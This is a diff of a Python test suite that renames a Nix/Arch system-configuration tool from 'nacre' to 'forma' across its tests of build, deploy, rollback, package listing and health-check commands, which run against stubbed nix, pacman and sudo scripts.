@@ -1,5 +1,5 @@
 # pyright: standard
-"""Run the built nacre command against fake nix, sudo and Home Manager state."""
+"""Run the built forma command against fake nix, sudo and Home Manager state."""
 
 import datetime
 import errno
@@ -20,7 +20,7 @@ import unittest
 from pathlib import Path
 
 PACKAGE_SOURCE = Path(sys.argv.pop())
-NACRE = sys.argv.pop()
+FORMA = sys.argv.pop()
 NIX = shutil.which("nix") or ""
 # The question of the AUR review.
 QUESTION = "[a]ccept"
@@ -78,13 +78,13 @@ def table_cells(stdout: str) -> list[list[str]]:
     ]
 
 
-class NacreTests(unittest.TestCase):
+class FormaTests(unittest.TestCase):
     def setUp(self):
         temporary = tempfile.TemporaryDirectory()
         self.addCleanup(temporary.cleanup)
         self.root = Path(temporary.name)
         self.home = self.root / "home"
-        self.flake = self.home / ".config/nacre"
+        self.flake = self.home / ".config/forma"
         self.flake.mkdir(parents=True)
         (self.flake / "flake.nix").write_text("{}")
         self.calls = self.root / "calls"
@@ -105,11 +105,11 @@ class NacreTests(unittest.TestCase):
             'if [[ " $* " == *"lib.packageManifest"* && -z ${FAKE_EVAL:-} ]]; then\n'
             '  echo "[]"; exit 0\n'
             "fi\n"
-            'if [[ " $* " == *" eval "* && -n ${NACRE_TEST_STORE:-} ]]; then\n'
-            f'  exec {NIX} --store "$NACRE_TEST_STORE" "$@"\n'
+            'if [[ " $* " == *" eval "* && -n ${FORMA_TEST_STORE:-} ]]; then\n'
+            f'  exec {NIX} --store "$FORMA_TEST_STORE" "$@"\n'
             "fi\n"
-            'if [[ -n ${NACRE_TEST_TRACKED:-} && " $* " == *" build "* ]]; then\n'
-            '  git -C "$NACRE_TEST_TRACKED" ls-files --error-unmatch -- runners/frontend.toml '
+            'if [[ -n ${FORMA_TEST_TRACKED:-} && " $* " == *" build "* ]]; then\n'
+            '  git -C "$FORMA_TEST_TRACKED" ls-files --error-unmatch -- runners/frontend.toml '
             "runners/base.toml runners/ca/public.crt > /dev/null || exit 91\n"
             "fi\n"
             'if [[ " $* " == *" flake update "* ]]; then\n'
@@ -146,9 +146,9 @@ class NacreTests(unittest.TestCase):
         path.write_text(f"#!{shutil.which('bash')}\n" + body + "\n")
         path.chmod(0o755)
 
-    def run_nacre(self, *args, timeout=None, **env):
+    def run_forma(self, *args, timeout=None, **env):
         return subprocess.run(
-            [NACRE, *args],
+            [FORMA, *args],
             env=self.env | env,
             capture_output=True,
             text=True,
@@ -158,10 +158,10 @@ class NacreTests(unittest.TestCase):
     def recorded(self):
         return self.calls.read_text().splitlines() if self.calls.exists() else []
 
-    def run_nacre_tty(self, *args, **env):
+    def run_forma_tty(self, *args, **env):
         master, slave = pty.openpty()
         process = subprocess.Popen(
-            [NACRE, *args],
+            [FORMA, *args],
             env=(self.env | env),
             stdin=subprocess.DEVNULL,
             stdout=slave,
@@ -171,12 +171,12 @@ class NacreTests(unittest.TestCase):
 
         return self.read_terminal(process, master)
 
-    def run_nacre_half_tty(self, piped, *args):
-        """Run nacre with the stream `piped` in a pipe and the other on a
+    def run_forma_half_tty(self, piped, *args):
+        """Run forma with the stream `piped` in a pipe and the other on a
         terminal; return the text of the pipe and of the terminal."""
         master, slave = pty.openpty()
         process = subprocess.Popen(
-            [NACRE, *args],
+            [FORMA, *args],
             env=self.env,
             stdin=subprocess.DEVNULL,
             stdout=subprocess.PIPE if piped == "stdout" else slave,
@@ -233,10 +233,10 @@ class NacreTests(unittest.TestCase):
             self.assertTrue(last_code_resets(line), repr(line))
 
     def test_cached_build_reports_artifact_only_after_success(self):
-        result = self.run_nacre("build")
+        result = self.run_forma("build")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertIn(str(self.root / "artifact"), result.stdout)
-        failed = self.run_nacre("build", NIX_STATUS="7")
+        failed = self.run_forma("build", NIX_STATUS="7")
         self.assertEqual(failed.returncode, 7)
         self.assertEqual(failed.stdout, "")
         self.assertFalse(any(call.startswith("deploy") for call in self.recorded()))
@@ -247,7 +247,7 @@ class NacreTests(unittest.TestCase):
 
     def test_native_output_colors_follow_terminal_policy(self):
         self.color_terminal()
-        self.env |= self.packages_fixture() | {"NACRE_ROOT": str(self.root)}
+        self.env |= self.packages_fixture() | {"FORMA_ROOT": str(self.root)}
         self.script(self.root / "bin/systemctl", "exit 1")
         self.system_generations("nix-config-system")
         log = self.root / "var/log/pacman.log"
@@ -256,7 +256,7 @@ class NacreTests(unittest.TestCase):
             "[2026-01-02T00:00:00+0000] [ALPM] upgraded kitty (0.48.2-1 -> 0.49.2-1)\n"
         )
         # The refusal of this checkout names its path, which holds a command.
-        named = self.root / "nacre switch"
+        named = self.root / "forma switch"
         named.mkdir()
         (named / "flake.nix").write_text("{}")
         outputs = {}
@@ -273,14 +273,14 @@ class NacreTests(unittest.TestCase):
             ("refusal", ("--dir", str(named), "upgrade", "self")),
         ):
             with self.subTest(args=args):
-                plain = self.run_nacre(*args)
+                plain = self.run_forma(*args)
                 expected = plain.stdout + plain.stderr
-                code, colored = self.run_nacre_tty(*args)
+                code, colored = self.run_forma_tty(*args)
                 outputs[command] = colored
                 self.assertEqual(code, plain.returncode)
                 self.assert_styled(colored, expected)
                 for disabled in ({"NO_COLOR": ""}, {"TERM": "dumb"}, {"CI": "1"}):
-                    code, output = self.run_nacre_tty(*args, **disabled)
+                    code, output = self.run_forma_tty(*args, **disabled)
                     self.assertEqual(code, plain.returncode)
                     self.assertEqual(output, expected)
 
@@ -289,7 +289,7 @@ class NacreTests(unittest.TestCase):
             self.assertNotEqual(style_at(health, "warn"), style_at(health, "ok"))
 
         with self.subTest("a hint is one style"):
-            self.assertTrue(style_at(outputs["checkhealth"], "nacre upgrade aur"))
+            self.assertTrue(style_at(outputs["checkhealth"], "forma upgrade aur"))
 
         with self.subTest("the active generation differs"):
             listing = outputs["generations"]
@@ -309,28 +309,28 @@ class NacreTests(unittest.TestCase):
 
         for command, message in (
             ("no checkout", "no checkout found"),
-            ("refusal", f"{named}/flake.nix must set the nacre input URL"),
+            ("refusal", f"{named}/flake.nix must set the forma input URL"),
         ):
             with self.subTest("an error is plain after its prefix", command=command):
                 error = outputs[command]
-                self.assertTrue(style_at(error, "nacre:"))
+                self.assertTrue(style_at(error, "forma:"))
                 self.assertEqual(style_at(error, message), "")
 
     def test_each_stream_follows_its_own_terminal(self):
         self.color_terminal()
-        self.env["NACRE_ROOT"] = str(self.root)
+        self.env["FORMA_ROOT"] = str(self.root)
         refused = ("--dir", str(self.root), "build")
-        piped, _ = self.run_nacre_half_tty("stdout", "status")
+        piped, _ = self.run_forma_half_tty("stdout", "status")
         self.assertIn("Checkout", piped)
         self.assertNotIn("\033", piped)
-        _, terminal = self.run_nacre_half_tty("stdout", *refused)
-        self.assertTrue(style_at(terminal, "nacre:"))
-        piped, _ = self.run_nacre_half_tty("stderr", *refused)
-        self.assertIn("nacre: no checkout found", piped)
+        _, terminal = self.run_forma_half_tty("stdout", *refused)
+        self.assertTrue(style_at(terminal, "forma:"))
+        piped, _ = self.run_forma_half_tty("stderr", *refused)
+        self.assertIn("forma: no checkout found", piped)
         self.assertNotIn("\033", piped)
 
     def test_entrypoint_never_writes_bytecode_beside_its_package(self):
-        package = self.root / "nacre"
+        package = self.root / "forma"
         shutil.copytree(PACKAGE_SOURCE, package)
         package.chmod(0o755)
         cli = package / "cli.py"
@@ -341,27 +341,27 @@ class NacreTests(unittest.TestCase):
         (self.root / "first.pth").write_text(
             f"import sys; sys.path.insert(0, {str(self.root)!r})\n"
         )
-        result = self.run_nacre("--version", NIX_PYTHONPATH=str(self.root))
+        result = self.run_forma("--version", NIX_PYTHONPATH=str(self.root))
         self.assertEqual(result.returncode, 0, result.stderr)
-        self.assertIn("nacre fixture-bytecode-check", result.stdout)
+        self.assertIn("forma fixture-bytecode-check", result.stdout)
         self.assertEqual(list(package.rglob("*.pyc")), [])
 
     def test_checkout_resolution(self):
         other = self.root / "other"
         other.mkdir()
         (other / "flake.nix").write_text("{}")
-        self.run_nacre("build")
+        self.run_forma("build")
         self.assertIn(f"{self.flake}#deployment", self.recorded()[-1])
-        self.run_nacre("build", NACRE_DIR=str(other))
+        self.run_forma("build", FORMA_DIR=str(other))
         self.assertIn(f"{other}#deployment", self.recorded()[-1])
-        self.run_nacre("build", NACRE_DIR="")
+        self.run_forma("build", FORMA_DIR="")
         self.assertIn(f"{self.flake}#deployment", self.recorded()[-1])
-        result = self.run_nacre("--dir", str(self.root), "build")
+        result = self.run_forma("--dir", str(self.root), "build")
         self.assertEqual(result.returncode, 2)
         self.assertIn("no checkout found", result.stderr)
 
     def test_deployment_modes_and_recorded_switches(self):
-        state = self.home / ".local/state/nacre/last-switch"
+        state = self.home / ".local/state/forma/last-switch"
         for command, expected in (
             ("plan", "deploy --plan"),
             ("uninstall", "deploy --uninstall"),
@@ -369,21 +369,21 @@ class NacreTests(unittest.TestCase):
         ):
             with self.subTest(command):
                 state.unlink(missing_ok=True)
-                result = self.run_nacre(command)
+                result = self.run_forma(command)
                 self.assertEqual(result.returncode, 0, result.stderr)
                 self.assertEqual(self.recorded()[-1].rstrip(), expected)
                 self.assertEqual(state.exists(), command == "switch")
 
         state.unlink()
-        result = self.run_nacre("forget", "file:hosts")
+        result = self.run_forma("forget", "file:hosts")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(self.recorded()[-1].rstrip(), "deploy --forget file:hosts")
         self.assertFalse(state.exists())
         for args in (["forget"], ["forget", "a", "b"]):
             with self.subTest(args):
-                self.assertEqual(self.run_nacre(*args).returncode, 2)
+                self.assertEqual(self.run_forma(*args).returncode, 2)
 
-        result = self.run_nacre("--verbose", "upgrade", "system", DEPLOY_STATUS="3")
+        result = self.run_forma("--verbose", "upgrade", "system", DEPLOY_STATUS="3")
         # checkhealth reports after an update; the update's status stays the result.
         self.assertEqual(result.returncode, 3)
         self.assertRegex(result.stdout, r"(?m)^(ok|warn) +pending ")
@@ -392,48 +392,48 @@ class NacreTests(unittest.TestCase):
         self.assertFalse(state.exists())
 
     def test_input_overrides_reach_every_nix_call(self):
-        override = ("--override-input", "nacre", "path:/src/nacre")
-        self.assertEqual(self.run_nacre(*override, "switch").returncode, 0)
-        self.assertEqual(self.run_nacre(*override, "check").returncode, 0)
+        override = ("--override-input", "forma", "path:/src/forma")
+        self.assertEqual(self.run_forma(*override, "switch").returncode, 0)
+        self.assertEqual(self.run_forma(*override, "check").returncode, 0)
         nix_calls = [call for call in self.recorded() if call.startswith("nix ")]
         self.assertEqual(len(nix_calls), 2)
         for call in nix_calls:
             self.assertIn(" ".join(override), call)
 
-        self.assertEqual(self.run_nacre("--override-input", "nacre").returncode, 2)
+        self.assertEqual(self.run_forma("--override-input", "forma").returncode, 2)
 
     def test_noctalia_uses_the_checkout_and_input_overrides(self):
-        override = ("--override-input", "nacre", "path:/src/nacre")
-        self.assertEqual(self.run_nacre(*override, "noctalia", "deploy").returncode, 0)
+        override = ("--override-input", "forma", "path:/src/forma")
+        self.assertEqual(self.run_forma(*override, "noctalia", "deploy").returncode, 0)
         tail = self.recorded()[-1].split(" -- ", 1)[1]
         self.assertEqual(tail, f"deploy --repo {self.flake} {' '.join(override)}")
-        self.run_nacre(*override, "noctalia", "capture", "--repo", "/elsewhere")
+        self.run_forma(*override, "noctalia", "capture", "--repo", "/elsewhere")
         tail = self.recorded()[-1].split(" -- ", 1)[1]
         self.assertEqual(
-            tail, "capture --repo /elsewhere --override-input nacre path:/src/nacre"
+            tail, "capture --repo /elsewhere --override-input forma path:/src/forma"
         )
 
     def test_noctalia_deploy_on_nixos_records_the_switch(self):
         (self.root / "etc").mkdir(exist_ok=True)
         (self.root / "etc/NIXOS").write_text("")
-        self.env["NACRE_ROOT"] = str(self.root)
-        state = self.home / ".local/state/nacre/last-switch"
+        self.env["FORMA_ROOT"] = str(self.root)
+        state = self.home / ".local/state/forma/last-switch"
         deployment = "/nix/store/0000-fixture-deployment"
         # A switch whose verification failed: the record and the tool's status.
-        result = self.run_nacre(
+        result = self.run_forma(
             "noctalia", "deploy", FAKE_REPORT=deployment, NIX_STATUS="1"
         )
         self.assertEqual(result.returncode, 1)
         self.assertEqual(state.read_text().split()[1:], ["unknown", deployment])
         # No switch: the record stays.
         state.write_text("earlier\n")
-        result = self.run_nacre("noctalia", "deploy", "--dry-run")
+        result = self.run_forma("noctalia", "deploy", "--dry-run")
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(state.read_text(), "earlier\n")
-        # An interrupt after the switch: nacre still records it; the tool dies
+        # An interrupt after the switch: forma still records it; the tool dies
         # by SIGINT, which shows that it kept the default action.
         interrupted = subprocess.run(
-            [NACRE, "noctalia", "deploy"],
+            [FORMA, "noctalia", "deploy"],
             env=self.env | {"FAKE_REPORT": deployment, "FAKE_INTERRUPT": "1"},
             capture_output=True,
             text=True,
@@ -455,14 +455,14 @@ class NacreTests(unittest.TestCase):
             text=True,
             check=True,
         ).stdout.strip()
-        result = self.run_nacre(
+        result = self.run_forma(
             "noctalia", "deploy", "--repo", str(other), FAKE_REPORT=deployment
         )
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertEqual(state.read_text().split()[1], head)
 
     def test_failed_build_never_deploys(self):
-        result = self.run_nacre("switch", NIX_STATUS="1")
+        result = self.run_forma("switch", NIX_STATUS="1")
         self.assertNotEqual(result.returncode, 0)
         self.assertFalse(any(call.startswith("deploy") for call in self.recorded()))
 
@@ -478,7 +478,7 @@ class NacreTests(unittest.TestCase):
                 configuration.write_text(f'{{\n  arch.snapshot = "{before}";\n}}\n')
                 # The day can change during the command.
                 dates = {yesterday()}
-                result = self.run_nacre("upgrade", "system", NACRE_ROOT=str(self.root))
+                result = self.run_forma("upgrade", "system", FORMA_ROOT=str(self.root))
                 dates.add(yesterday())
                 self.assertEqual(result.returncode, 0, result.stderr)
                 [locked] = re.findall(
@@ -490,8 +490,8 @@ class NacreTests(unittest.TestCase):
     def test_iso_bootstrap_keeps_the_date_of_its_base_installation(self):
         configuration = self.flake / "configuration.nix"
         configuration.write_text('{\n  arch.snapshot = "2020-01-01";\n}\n')
-        result = self.run_nacre(
-            "upgrade", "system", NACRE_ROOT=str(self.root), NACRE_KEEP_SNAPSHOT="1"
+        result = self.run_forma(
+            "upgrade", "system", FORMA_ROOT=str(self.root), FORMA_KEEP_SNAPSHOT="1"
         )
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertIn('arch.snapshot = "2020-01-01";', configuration.read_text())
@@ -515,28 +515,28 @@ class NacreTests(unittest.TestCase):
         return profiles / profile
 
     def test_rollback_runs_an_earlier_arch_deployment(self):
-        env = {"NACRE_ROOT": str(self.root)}
+        env = {"FORMA_ROOT": str(self.root)}
         current = self.system_generations("nix-config-system")
-        listing = self.run_nacre("generations", **env)
+        listing = self.run_forma("generations", **env)
         self.assertEqual(listing.returncode, 0, listing.stderr)
         self.assertEqual(
             [line.split()[:2] for line in listing.stdout.splitlines()][-1], ["*", "7"]
         )
-        self.assertEqual(self.run_nacre("rollback", **env).returncode, 0)
+        self.assertEqual(self.run_forma("rollback", **env).returncode, 0)
         self.assertEqual(self.recorded(), ["deployment 5 --update"])
-        self.run_nacre("rollback", "3", **env)
+        self.run_forma("rollback", "3", **env)
         self.assertEqual(self.recorded()[-1], "deployment 3 --update")
         current.unlink()
         current.symlink_to("nix-config-system-3-link")
-        result = self.run_nacre("rollback", **env)
+        result = self.run_forma("rollback", **env)
         self.assertEqual(result.returncode, 1)
         self.assertIn("no system generation", result.stderr)
 
     def test_changes_lists_package_events_since_the_last_update(self):
         log = self.root / "var/log/pacman.log"
         log.parent.mkdir(parents=True)
-        env = {"NACRE_ROOT": str(self.root)}
-        result = self.run_nacre("changes", **env)
+        env = {"FORMA_ROOT": str(self.root)}
+        result = self.run_forma("changes", **env)
         self.assertEqual(result.returncode, 2)
         self.assertIn("--since", result.stderr)
 
@@ -550,7 +550,7 @@ class NacreTests(unittest.TestCase):
             f"[{at(-60)}] [ALPM] upgraded before (1-1 -> 1-2)\n"
             f"[{at(-60)}] [PACMAN] Running 'pacman -Syu'\n"
         )
-        self.run_nacre("upgrade", "system", DEPLOY_STATUS="75", **env)
+        self.run_forma("upgrade", "system", DEPLOY_STATUS="75", **env)
         with log.open("a") as stream:
             stream.write(
                 f"[{at(1)}] [ALPM] upgraded kitty (0.48.2-1 -> 0.49.2-1)\n"
@@ -559,7 +559,7 @@ class NacreTests(unittest.TestCase):
                 f"[{at(1)}] [ALPM] upgraded hyprland (0.56.2-3 -> 0.56.2-4)\n"
             )
 
-        result = self.run_nacre("changes", **env)
+        result = self.run_forma("changes", **env)
         self.assertEqual(result.returncode, 0, result.stderr)
         self.assertNotIn("before", result.stdout)
         lines = [line.split() for line in result.stdout.splitlines()]
@@ -577,13 +577,13 @@ class NacreTests(unittest.TestCase):
                 ["kvantum", "1.1-1"],
             ],
         )
-        result = self.run_nacre("changes", "--since", at(-90)[:10], **env)
+        result = self.run_forma("changes", "--since", at(-90)[:10], **env)
         self.assertIn("before", result.stdout)
 
     def test_doctor_reports_what_needs_attention(self):
         (self.root / "manifest.json").write_text("[]")
         env = {
-            "NACRE_ROOT": str(self.root),
+            "FORMA_ROOT": str(self.root),
             "FAKE_EVAL": str(self.root / "manifest.json"),
         }
         bin_dir = self.root / "bin"
@@ -620,9 +620,9 @@ class NacreTests(unittest.TestCase):
         profiles.mkdir(parents=True)
         (profiles / "home-manager-1-link").symlink_to(self.root / "generation-1")
         (profiles / "home-manager").symlink_to("home-manager-1-link")
-        self.run_nacre("switch", **env)
+        self.run_forma("switch", **env)
 
-        result = self.run_nacre("checkhealth", **env)
+        result = self.run_forma("checkhealth", **env)
         self.assertEqual(result.returncode, 0, result.stdout)
         self.assertTrue(
             all(line.startswith("ok") for line in result.stdout.splitlines())
@@ -633,11 +633,11 @@ class NacreTests(unittest.TestCase):
         (snapshot / "noctalia/config.toml").write_text("")
         self.script(
             bin_dir / "noctalia-config",
-            'echo "Uncaptured Noctalia changes in: bar; run nacre noctalia capture"\n'
+            'echo "Uncaptured Noctalia changes in: bar; run forma noctalia capture"\n'
             "exit 3",
         )
         (snapshot / "noctalia/config.toml").unlink()
-        baseline_only = self.run_nacre("checkhealth", **env)
+        baseline_only = self.run_forma("checkhealth", **env)
         self.assertIn("Uncaptured Noctalia changes in: bar", baseline_only.stdout)
 
         pending = self.root / "var/lib/nix-config/arch"
@@ -646,7 +646,7 @@ class NacreTests(unittest.TestCase):
         (self.home / ".config/kitty").mkdir(parents=True)
         (self.home / ".config/kitty/kitty.conf.bak").write_text("")
         source.unlink()
-        result = self.run_nacre(
+        result = self.run_forma(
             "checkhealth",
             KERNEL="7.2.6-arch2-1",
             FAILED='[{"unit": "broken.service", "active": "failed"}]',
@@ -707,7 +707,7 @@ class NacreTests(unittest.TestCase):
             row("bat", "bat", "home-manager", "profile-base", "default", [user]),
             row("jq", "jq", "home-manager", "profile-base", "default", [user]),
             row("yq", "yq", "home-manager", "machine", "machine", ["someone-else"]),
-            row("nacre", None, "home-manager", "nacre", "required", [user]),
+            row("forma", None, "home-manager", "forma", "required", [user]),
             # A home's own gh and jq: a name with two rows.
             row("gh", None, "home-manager", "home-manager", "home", [user]),
             row("jq", None, "home-manager", "home-manager", "home", [user]),
@@ -745,7 +745,7 @@ class NacreTests(unittest.TestCase):
         generation = self.root / "generation-3"
         generation.mkdir()
         (generation / "nix-config-packages.json").write_text(
-            json.dumps(["bat", "gh", "nacre"])
+            json.dumps(["bat", "gh", "forma"])
         )
         # The home's own jq leaves the declared jq pending.
         (generation / "nix-config-home-packages.json").write_text(
@@ -759,7 +759,7 @@ class NacreTests(unittest.TestCase):
         return {"FAKE_EVAL": str(self.root / "manifest.json")}
 
     def test_packages_lists_each_package_with_its_manager_and_state(self):
-        result = self.run_nacre("packages", **self.packages_fixture())
+        result = self.run_forma("packages", **self.packages_fixture())
         self.assertEqual(result.returncode, 0, result.stderr)
         cells = table_cells(result.stdout)
         rows = {cell[0]: cell for cell in cells if cell[4] != "home"}
@@ -786,11 +786,11 @@ class NacreTests(unittest.TestCase):
         )
         self.assertEqual(rows["jq"][-1], "pending")
         self.assertEqual(rows["yq"][-1], "not in this home")
-        self.assertEqual(rows["nacre"][1:5], ["-", "Home Manager", "nacre", "required"])
+        self.assertEqual(rows["forma"][1:5], ["-", "Home Manager", "forma", "required"])
         self.assertEqual(len(rows), 12)
 
     def test_packages_reports_unmanaged_and_duplicate_packages(self):
-        result = self.run_nacre("packages", **self.packages_fixture())
+        result = self.run_forma("packages", **self.packages_fixture())
         self.assertEqual(result.returncode, 0, result.stderr)
         sections = {
             block.splitlines()[0].split()[0]: block.splitlines()[1:]
@@ -803,7 +803,7 @@ class NacreTests(unittest.TestCase):
         )
 
     def test_packages_prints_the_report_as_json(self):
-        result = self.run_nacre("packages", "--json", **self.packages_fixture())
+        result = self.run_forma("packages", "--json", **self.packages_fixture())
         self.assertEqual(result.returncode, 0, result.stderr)
         report = json.loads(result.stdout)
         self.assertEqual(set(report), {"packages", "unmanaged", "duplicates"})
@@ -826,7 +826,7 @@ class NacreTests(unittest.TestCase):
         )
         self.assertEqual(rows["zen-browser"]["manager"], "aur")
         self.assertEqual(rows["gh"]["state"], "in this home")
-        self.assertEqual(rows["nacre"]["native"], None)
+        self.assertEqual(rows["forma"]["native"], None)
         self.assertEqual(rows["linux"]["hold"], True)
         self.assertEqual(report["unmanaged"], ["vim"])
         self.assertEqual(
@@ -837,20 +837,20 @@ class NacreTests(unittest.TestCase):
 
     def test_packages_reads_the_fixture_manifest_and_home_generation(self):
         # The fixture machine's real manifest and home generation.
-        manifest = os.environ["NACRE_FIXTURE_MANIFEST"]
-        generation = os.environ["NACRE_FIXTURE_GENERATION"]
+        manifest = os.environ["FORMA_FIXTURE_MANIFEST"]
+        generation = os.environ["FORMA_FIXTURE_GENERATION"]
         profiles = self.home / ".local/state/nix/profiles"
         profiles.mkdir(parents=True)
         (profiles / "home-manager-1-link").symlink_to(generation)
         (profiles / "home-manager").symlink_to("home-manager-1-link")
         self.script(self.root / "bin/pacman", "exit 0")
-        result = self.run_nacre("packages", FAKE_EVAL=manifest)
+        result = self.run_forma("packages", FAKE_EVAL=manifest)
         self.assertEqual(result.returncode, 0, result.stderr)
         # A name can have two rows, one of kind home.
         cells = table_cells(result.stdout)
         rows = {cell[0]: cell for cell in cells if cell[4] != "home"}
         home = {cell[0]: cell for cell in cells if cell[4] == "home"}
-        for name in ("nacre", "noctalia-config", "nix-output-monitor"):
+        for name in ("forma", "noctalia-config", "nix-output-monitor"):
             with self.subTest(name):
                 self.assertEqual(rows[name][2], "Home Manager")
                 self.assertEqual(rows[name][5], "in this home")
@@ -864,7 +864,7 @@ class NacreTests(unittest.TestCase):
                 self.assertEqual(home[name][5], "in this home")
 
         self.assertNotIn("noctalia-config", home)
-        self.assertEqual(rows["nacre"][1], "-")
+        self.assertEqual(rows["forma"][1], "-")
         # A Home Manager package keeps its Arch name for duplicate detection.
         self.assertEqual(rows["nix-output-monitor"][1], "nix-output-monitor")
         self.assertEqual(rows["sunshine"][2], "LizardByte")
@@ -883,7 +883,7 @@ class NacreTests(unittest.TestCase):
         skip = self.home / ".local/state/nix-config/session-lock-skip"
 
         def finding(**env: str) -> str:
-            result = self.run_nacre("checkhealth", NACRE_ROOT=str(self.root), **env)
+            result = self.run_forma("checkhealth", FORMA_ROOT=str(self.root), **env)
             (line,) = (
                 line
                 for line in result.stdout.splitlines()
@@ -916,9 +916,9 @@ class NacreTests(unittest.TestCase):
         service.write_text("password optional pam_gnome_keyring.so\n")
 
         def finding(owner="u 12", locked="b false", program="gnome-keyring-d") -> str:
-            result = self.run_nacre(
+            result = self.run_forma(
                 "checkhealth",
-                NACRE_ROOT=str(self.root),
+                FORMA_ROOT=str(self.root),
                 OWNER=owner,
                 LOCKED=locked,
                 PROGRAM=program,
@@ -938,8 +938,8 @@ class NacreTests(unittest.TestCase):
         self.assertIn("keepassxc serves", finding(program="keepassxc"))
 
     def test_checkhealth_reports_duplicate_managers(self):
-        env = self.packages_fixture() | {"NACRE_ROOT": str(self.root)}
-        result = self.run_nacre("checkhealth", **env)
+        env = self.packages_fixture() | {"FORMA_ROOT": str(self.root)}
+        result = self.run_forma("checkhealth", **env)
         self.assertEqual(result.returncode, 1)
         found = [
             line
@@ -956,7 +956,7 @@ class NacreTests(unittest.TestCase):
         self.assertNotIn("pacman -Rns onlyoffice-bin", found[0])
 
         env["FAKE_EVAL_ERROR"] = "error: fixture evaluation failure"
-        result = self.run_nacre("checkhealth", **env)
+        result = self.run_forma("checkhealth", **env)
         self.assertEqual(result.returncode, 1)
         self.assertNotIn("Traceback", result.stderr)
         found = [
@@ -987,7 +987,7 @@ class NacreTests(unittest.TestCase):
         status = self.root / "pacman-status"
         # Replaces the pacman of the package fixture.
         env = self.packages_fixture() | {
-            "NACRE_ROOT": str(self.root),
+            "FORMA_ROOT": str(self.root),
             "FAKE_PATCHED": str(declared),
         }
         self.script(
@@ -1000,21 +1000,21 @@ class NacreTests(unittest.TestCase):
         )
         cases = (
             ("noctalia 5.6.0-2.1", "source-1", "5.6.0-2", None),
-            ("noctalia 5.6.0-2", "", "5.6.0-2", "run nacre upgrade system"),
-            ("noctalia 5.6.0-2.1", "source-0", "5.6.0-2", "run nacre upgrade system"),
+            ("noctalia 5.6.0-2", "", "5.6.0-2", "run forma upgrade system"),
+            ("noctalia 5.6.0-2.1", "source-0", "5.6.0-2", "run forma upgrade system"),
             (
                 "noctalia 5.6.0-2.1",
                 "source-1",
                 "5.6.0-3",
                 "repository has 5.6.0-3, the patch follows 5.6.0-2; "
-                "adopt a Nacre that follows 5.6.0-3, or set fixture.patch = false",
+                "adopt a Forma that follows 5.6.0-3, or set fixture.patch = false",
             ),
             (
                 "noctalia 5.6.0-2.1",
                 "source-1",
                 "5.5.0-1",
                 "repository has the older 5.5.0-1, the patch follows 5.6.0-2; "
-                "run nacre upgrade system later",
+                "run forma upgrade system later",
             ),
         )
         for installed, source, repository, problem in cases:
@@ -1023,7 +1023,7 @@ class NacreTests(unittest.TestCase):
             ):
                 marker.write_text(source + "\n")
                 status.write_text(f"{installed}\n{repository}\n")
-                result = self.run_nacre("checkhealth", **env)
+                result = self.run_forma("checkhealth", **env)
                 found = [
                     line
                     for line in result.stdout.splitlines()
@@ -1035,7 +1035,7 @@ class NacreTests(unittest.TestCase):
                 else:
                     self.assertTrue(found[0].startswith("warn"), found[0])
                     if repository == "5.5.0-1":
-                        self.assertNotIn("adopt a Nacre", found[0])
+                        self.assertNotIn("adopt a Forma", found[0])
 
                     self.assertIn(problem, found[0])
 
@@ -1056,13 +1056,13 @@ class NacreTests(unittest.TestCase):
             roots[name] = f"file://{root}"
 
         declared = self.root / "mirrors.json"
-        env = {"NACRE_ROOT": str(self.root), "FAKE_MIRRORS": str(declared)}
+        env = {"FORMA_ROOT": str(self.root), "FAKE_MIRRORS": str(declared)}
 
         def mirror_lines(names):
             declared.write_text(
                 json.dumps([f"{roots[name]}/$repo/os/$arch" for name in names])
             )
-            result = self.run_nacre("checkhealth", **env)
+            result = self.run_forma("checkhealth", **env)
             self.assertNotIn("Traceback", result.stderr)
 
             return result, [
@@ -1090,7 +1090,7 @@ class NacreTests(unittest.TestCase):
         env = self.packages_fixture() | {
             "FAKE_EVAL_ERROR": "error: fixture evaluation failure"
         }
-        result = self.run_nacre("packages", **env)
+        result = self.run_forma("packages", **env)
         self.assertNotEqual(result.returncode, 0)
         self.assertIn("error: fixture evaluation failure", result.stderr)
         self.assertEqual(result.stdout, "")
@@ -1146,7 +1146,7 @@ class NacreTests(unittest.TestCase):
             'printf "%s\\n" "-rwxr-xr-x 1 root root 10 Jan 1 1970 init"',
         )
 
-        return {"NACRE_INSTALL_ROOT": str(root), "USER": "alice"}
+        return {"FORMA_INSTALL_ROOT": str(root), "USER": "alice"}
 
     def test_install_writes_the_machine_then_plans_and_updates(self):
         valid = [f"https://m{n}.example.org/archlinux/$repo/os/$arch" for n in range(6)]
@@ -1163,7 +1163,7 @@ class NacreTests(unittest.TestCase):
                 ]
             )
         )
-        result = self.run_nacre(
+        result = self.run_forma(
             "install", "--role", "minimal", "--snapshot", "2026-01-02", "--yes", **env
         )
         self.assertEqual(result.returncode, 0, result.stderr)
@@ -1183,7 +1183,7 @@ class NacreTests(unittest.TestCase):
         ):
             self.assertIn(expected, written)
 
-        self.assertNotIn("@", written.replace("`nacre install`", ""))
+        self.assertNotIn("@", written.replace("`forma install`", ""))
         self.assertEqual(
             [call for call in self.recorded() if call.startswith("deploy")],
             ["deploy --plan", "deploy --update"],
@@ -1191,7 +1191,7 @@ class NacreTests(unittest.TestCase):
 
     def release_remote(self, *tags):
         """A local repository with one annotated release tag per commit."""
-        repo = self.root / "nacre-releases"
+        repo = self.root / "forma-releases"
         repo.mkdir()
         identity = ["-c", "user.name=t", "-c", "user.email=t@t"]
 
@@ -1213,37 +1213,37 @@ class NacreTests(unittest.TestCase):
         return str(repo), commits
 
     def released_tag(self):
-        return "v" + self.run_nacre("--version").stdout.split()[1]
+        return "v" + self.run_forma("--version").stdout.split()[1]
 
     def test_install_into_an_empty_directory_creates_a_machine_flake(self):
         env = self.prepare_install()
         tag = self.released_tag()
         remote, commits = self.release_remote("v0.0.1", tag)
-        env["NACRE_TEST_RELEASE_REMOTE"] = remote
+        env["FORMA_TEST_RELEASE_REMOTE"] = remote
         for revision, url in (
-            (commits[tag], f"github:abnertu/nacre/{tag}"),
-            (commits["v0.0.1"], "github:abnertu/nacre"),
+            (commits[tag], f"github:abnertu/forma/{tag}"),
+            (commits["v0.0.1"], "github:abnertu/forma"),
         ):
             with self.subTest(url=url):
                 machine = self.root / f"machine-{revision}"
-                result = self.run_nacre(
